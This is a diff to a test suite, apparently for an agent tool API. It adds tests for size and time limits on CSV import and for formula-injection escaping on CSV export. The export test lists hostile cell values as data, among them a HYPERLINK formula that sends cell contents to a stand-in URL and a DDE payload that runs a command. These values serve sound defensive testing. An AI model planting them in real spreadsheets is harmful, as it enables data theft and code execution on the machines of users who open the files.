@@ -159,6 +159,30 @@ describe("a CSV file", () => {
     for (const wrong of [{ databaseId }, { ...once, attachmentId: "x" }, { ...once, spaceId: hotel }, { csv: once.csv, spaceId: hotel }, { attachmentId: "x" }]) expect(await refused(tool("import_database", wrong))).toMatch(/Give|Leave/);
   });
 
+  it("is answered in few words, whatever it holds, and read in no time", async () => {
+    const tool = await agent();
+    const databaseId = await expenses(tool);
+    await tool("create_database_property", { databaseId, name: "Labels", type: "multi_select" });
+    const { id: page } = await tool("create_page", { spaceId: hotel, title: "Files" });
+    const tried = async (text: string, more: object = {}) => {
+      const answer = await tool("import_database", { databaseId, attachmentId: await upload(tool, page, "a.csv", Buffer.from(text)), dryRun: true, ...more });
+      expect(JSON.stringify(answer).length).toBeLessThan(150_000);
+      return answer;
+    };
+    expect((await tried(`${"t".repeat(1_000_000)},${"h".repeat(1_000_000)}\na,b`)).leftOutColumns).toEqual(["h".repeat(200)]);
+    const headers = await tried(`Nom,${Array.from({ length: 900 }, (_, i) => `${i}${"h".repeat(1_000)}`).join(",")}\na,b`);
+    expect(headers.leftOutColumnsCut).toBe(`Only the first ${headers.leftOutColumns.length} of 900 are listed.`);
+    const choices = Array.from({ length: 3_000 }, (_, i) => `choice ${i}`);
+    const { createdOptions } = await tried(`Nom,Labels\na,"${choices.join(",")}"`, { createOptions: true });
+    expect([createdOptions.Labels, createdOptions.LabelsCut]).toEqual([choices.slice(0, 1_000), "Only the first 1000 of 3000 are listed."]);
+    // Signs that nobody sees aren't handed on.
+    expect(await tried("Nom,Sec\u200bret\u{E0041}\na,b")).toMatchObject({ leftOutColumns: ["Secret"] });
+    const began = performance.now();
+    expect((await tried(`Nom,Date\na,"2027${" ".repeat(150_000)}x"`)).droppedValues.Date.count).toBe(1);
+    await tried(`Nom,New\n${`a,"2027-01-01${" ".repeat(15_000)}x"\n`.repeat(100)}`, { createColumns: true });
+    expect(performance.now() - began).toBeLessThan(4_000);
+  });
+
   it("finds people only among those the person knows", async () => {
     const mia = await inviteUser(app, boris, { name: "Mia Berger", email: "mia@example.com", password: "password-of-mia" });
     await inviteUser(app, boris, { name: "Theo Stern", email: "theo@example.com", password: "password-of-theo" });
@@ -210,6 +234,25 @@ describe("a view as a file", () => {
     const { url } = await tool("create_database_export", { databaseId, format: "csv", viewId: view.id });
     await tool("delete_database_view", { databaseId, viewId: view.id });
     expect((await fetch(local(url))).status).toBe(404);
+  });
+
+  it("holds no formula but text for a spreadsheet, and comes back as it was", async () => {
+    const tool = await agent();
+    const databaseId = (await tool("create_database", { spaceId: hotel, title: "Answers", columns: [{ name: "=1+1", type: "text" }, { name: "Sum", type: "number" }, { name: "Kind", type: "select", options: ["@home"] }] })).id as string;
+    const texts = ['=HYPERLINK("https://example.org/?"&A1)', "+1+cmd|' /C calc'!A0", "-2+A1", "- towels", "a =1", "'=1", "''-x", "'tis", "@SUM(A1)", "-12", "+49 30 1234-5", "a = b"];
+    await tool("add_database_rows", { databaseId, items: texts.map((text, i) => ({ values: { Nom: text, "=1+1": text, Sum: -i - 0.5, Kind: "@home" } })) });
+    const rows = async () => (await rowsOf(tool, databaseId)).map(({ title, values }) => [title, values["=1+1"], values.Sum, values.Kind]);
+    const before = await rows();
+    for (const [format, comma] of [["csv", "."], ["csv_semicolon", ","]] as const) {
+      const csv = await (await fetch(local((await tool("create_database_export", { databaseId, format })).url))).text();
+      const [header, ...lines] = parseCsv(csv) as [string[], ...string[][]];
+      expect(header).toEqual(["Nom", "'=1+1", "Sum", "Kind"]);
+      expect(lines.map(([name]) => name)).toEqual([...texts.slice(0, 4).map((text) => `'${text}`), "a =1", "''=1", "'''-x", "'tis", "'@SUM(A1)", "-12", "+49 30 1234-5", "a = b"]);
+      expect(lines[0]).toEqual([`'${texts[0]}`, `'${texts[0]}`, `-0${comma}5`, "'@home"]);
+      await tool("trash_page", { pageIds: (await rowsOf(tool, databaseId)).map(({ id }) => id), confirm: true });
+      expect(await tool("import_database", { databaseId, csv })).toMatchObject({ added: texts.length, leftOutColumns: [], droppedValues: {} });
+      expect(await rows()).toEqual(before);
+    }
   });
 
   it("holds no more than the connection reaches, and ends with it", async () => {
